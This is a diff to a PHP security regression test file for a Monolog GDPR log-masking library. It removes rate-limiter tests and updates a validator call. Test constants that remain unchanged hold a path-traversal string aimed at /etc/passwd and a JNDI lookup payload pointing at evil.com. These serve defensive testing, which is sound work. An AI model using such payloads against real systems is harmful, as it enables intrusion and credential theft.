@@ -17,7 +17,6 @@ use Monolog\LogRecord;
 use Monolog\Level;
 use Ivuorinen\MonologGdprFilter\GdprProcessor;
 use Ivuorinen\MonologGdprFilter\MaskConstants;
-use Ivuorinen\MonologGdprFilter\RateLimiter;
 use Ivuorinen\MonologGdprFilter\RateLimitedAuditLogger;
 use Ivuorinen\MonologGdprFilter\FieldMaskConfig;
 use Ivuorinen\MonologGdprFilter\Exceptions\GdprProcessorException;
@@ -40,10 +39,8 @@ use InvalidArgumentException;
  * - Concurrent access safety
  *
  * @psalm-api
- * @psalm-suppress DeprecatedMethod - Tests for deprecated PatternValidator API
  */
 #[CoversClass(GdprProcessor::class)]
-#[CoversClass(RateLimiter::class)]
 #[CoversClass(RateLimitedAuditLogger::class)]
 #[CoversClass(FieldMaskConfig::class)]
 class SecurityRegressionTest extends TestCase
@@ -53,15 +50,6 @@ class SecurityRegressionTest extends TestCase
     private const string MALICIOUS_PATH_PASSWD = '../../../etc/passwd';
     private const string MALICIOUS_PATH_JNDI = '${jndi:ldap://evil.com/}';
     private const string FAKE_REDIS_CONNECTION = 'redis://fake-test-user:fake-test-pass@example.test:6379';
-
-    #[\Override]
-    protected function setUp(): void
-    {
-        parent::setUp();
-
-        // Clear any static state
-        RateLimiter::clearAll();
-    }
 
     /**
      * SECURITY TEST: ReDoS (Regular Expression Denial of Service) Protection
@@ -132,7 +120,7 @@ class SecurityRegressionTest extends TestCase
         ];
 
         // Should not throw exceptions
-        PatternValidator::validateAll($legitimatePatterns);
+        new PatternValidator()->validateAllPatterns($legitimatePatterns);
 
         // Should be able to create processor
         $processor = $this->createProcessor(
@@ -400,47 +388,6 @@ class SecurityRegressionTest extends TestCase
     }
 
     /**
-     * SECURITY TEST: Rate Limiter DoS Prevention
-     *
-     * Ensures rate limiter cannot be used for DoS attacks.
-     */
-    #[Test]
-    public function rateLimiterDosAttackPrevention(): void
-    {
-        $rateLimiter = new RateLimiter(5, 60);
-
-        // Attempt to overwhelm with many different keys
-        $startMemory = memory_get_usage(true);
-
-        for ($i = 0; $i < 10000; $i++) {
-            $rateLimiter->isAllowed('attack_key_' . $i);
-        }
-
-        $endMemory = memory_get_usage(true);
-        $memoryIncrease = $endMemory - $startMemory;
-
-        // Memory increase should be reasonable (cleanup should prevent unbounded growth)
-        $this->assertLessThan(
-            50 * 1024 * 1024,
-            $memoryIncrease,
-            'Rate limiter should not allow unbounded memory growth'
-        );
-
-        // Memory stats should show reasonable usage
-        $stats = RateLimiter::getMemoryStats();
-        $this->assertLessThanOrEqual(
-            10000,
-            $stats['total_keys'],
-            'Should not retain significantly more keys than created'
-        );
-        $this->assertLessThan(
-            10 * 1024 * 1024,
-            $stats['estimated_memory_bytes'],
-            'Memory usage should be bounded'
-        );
-    }
-
-    /**
      * SECURITY TEST: Concurrent Access Safety
      *
      * Simulates concurrent access to test for race conditions.
@@ -631,14 +578,5 @@ class SecurityRegressionTest extends TestCase
 
         $this->assertInstanceOf(LogRecord::class, $result);
         $this->assertArrayHasKey('boundary_value', $result->context);
-    }
-
-    #[\Override]
-    protected function tearDown(): void
-    {
-        // Clean up any static state
-        RateLimiter::clearAll();
-
-        parent::tearDown();
     }
 }
